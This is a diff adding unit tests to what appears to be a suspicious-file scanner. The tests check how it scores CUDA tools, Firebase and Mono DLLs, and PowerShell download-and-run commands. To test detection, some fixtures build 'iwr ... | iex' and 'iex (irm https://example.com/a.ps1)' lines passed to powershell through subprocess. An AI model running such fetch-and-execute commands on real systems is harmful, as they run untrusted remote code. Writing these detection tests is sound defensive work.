@@ -124,6 +124,34 @@ class Makers(unittest.TestCase):
             self.assertGreaterEqual(claim, 10)
             self.assertEqual(build, 0)
 
+    def test_a_tool_of_cuda(self):
+        """ptxas.exe, which comes with AI packages for Python, was Suspicious (30)."""
+        inside = b'MZ' + b'\0'.join((b'.nv.info', b'.nv.constant0', b'.nv.shared', b'.nv.global', b'.nv.callgraph', b'EIATTR_REGCOUNT'))
+        self.assertTrue(E.cuda_tool(inside, 'ptxas.exe', 'PTXAS.EXE', [b'KERNEL32.dll']))
+        for how, x in {'renamed': (inside, 'svchost.exe', 'PTXAS.EXE', ['kernel32.dll']), 'only the name': (b'MZ .nv.info', 'ptxas.exe', 'PTXAS.EXE', ['kernel32.dll']),
+                       'another program': (inside, 'setup.exe', 'setup.exe', ['kernel32.dll']), 'reaches the internet': (inside, 'ptxas.exe', 'PTXAS.EXE', ['kernel32.dll', 'ws2_32.dll'])}.items():
+            self.assertFalse(E.cuda_tool(*x), how)
+
+    def test_firebase_in_a_unity_game(self):
+        def rate(**more):
+            r = E.new_result('C:\\Users\\example\\Game\\Firebase.App.dll')
+            r.update({'kind': 'pe', 'company': 'Google Inc.', 'original_name': 'Firebase.App.dll', 'looks': 0.0002, 'downloaded': True})
+            r['details'].update({'product': 'Firebase', 'program': '32-bit DLL (.NET)'})
+            r['details'].update(more.pop('details', {}))
+            r.update(more)
+            E.apply_signature(r, 'NotSigned', '', '')
+            return sum(p for p, t, h in r['reasons'])
+        self.assertLess(rate(), 20)
+        for more in ({'looks': 0.3}, {'original_name': 'a.dll'}, {'details': {'program': '64-bit program'}}, {'details': {'product': 'Chrome'}}, {'company': 'Google LLC'}):
+            self.assertGreaterEqual(rate(**more), 40, more)
+
+    def test_monos_library_for_encryption(self):
+        dpapi, keys = (12, 'can decrypt passwords Windows has saved (DPAPI)', False), (10, 'can record keystrokes', False)
+        maker, name = 'Mono development team', 'System.Security.dll'
+        self.assertEqual([x[0] for x in E.mono_security([(5, 'not digitally signed', False), dpapi], maker, name, name)], [5, 2])
+        for x in (([dpapi, keys], maker, name, name), ([dpapi], 'Somebody', name, name), ([dpapi], maker, name, 'a.dll'), ([dpapi], maker, 'a.dll', 'a.dll'), ([keys], maker, name, name)):
+            self.assertEqual(E.mono_security(*x), x[0])
+
     def test_a_certificate_of_its_own(self):
         def rate(**more):
             r = E.new_result('UnityPlayer.dll')
@@ -234,6 +262,30 @@ class Texts(unittest.TestCase):
                               ('https://hf.co/cli/install.sh', ' -- a b')):
             with self.subTest(address, more=more):
                 self.assertGreaterEqual(rate(address, more), 20)
+
+    def test_a_makers_command_with_options(self):
+        """huggingface_hub's _cli_utils.py was Suspicious (35)."""
+        def rate(address, call='iwr -useb ', before='', after=')))'):
+            text = 'import subprocess\nx = "' + before + P('& ([scriptblock]::Create((') + P(call) + address + after + ' -Quiet"\nsubprocess.run(["power' + 'shell", "-Command", x])\n'
+            r = E.new_result('tool.py')
+            E.analyze_blob(r, 'tool.py', text.encode(), E.new_ctx(), 0)
+            return sum(p for p, t, h in r['reasons'])
+        self.assertLess(rate('https://hf.co/cli/install.ps1'), 10)
+        self.assertLess(rate("'https://dot.net/v1/dotnet-install.ps1'", 'Invoke-WebRequest -UseBasicParsing '), 10)
+        for x in (('https://hf.co.example.com/cli/install.ps1',), ('https://example.com/install.ps1',), ('https://hf.co/cli/../someone/install.ps1',), ('http://hf.co/cli/install.ps1',),
+                  ('https://hf.co/cli/install.ps1', 'iwr -useb ', P('iex (irm https://example.com/a.ps1); ')),
+                  ('https://hf.co/cli/install.ps1', 'iwr -useb ', '', P(' https://example.com/a.ps1)))'))):
+            with self.subTest(x[0]):
+                self.assertGreaterEqual(rate(*x), 20)
+
+    def test_a_command_that_is_only_spoken_of(self):
+        def rate(address):
+            r = E.new_result('tool.py')
+            E.analyze_blob(r, 'tool.py', ('# see https://example.com\n# `' + P('iwr ') + address + P(' | iex') + '` cannot take parameters\nprint(1)\n').encode(), E.new_ctx(), 0)
+            return sum(p for p, t, h in r['reasons'])
+        self.assertLess(rate('...'), 10)
+        self.assertLess(rate('<url>'), 10)
+        self.assertGreaterEqual(rate('https://example.com/a.ps1'), 20)
 
 
 if __name__ == '__main__':
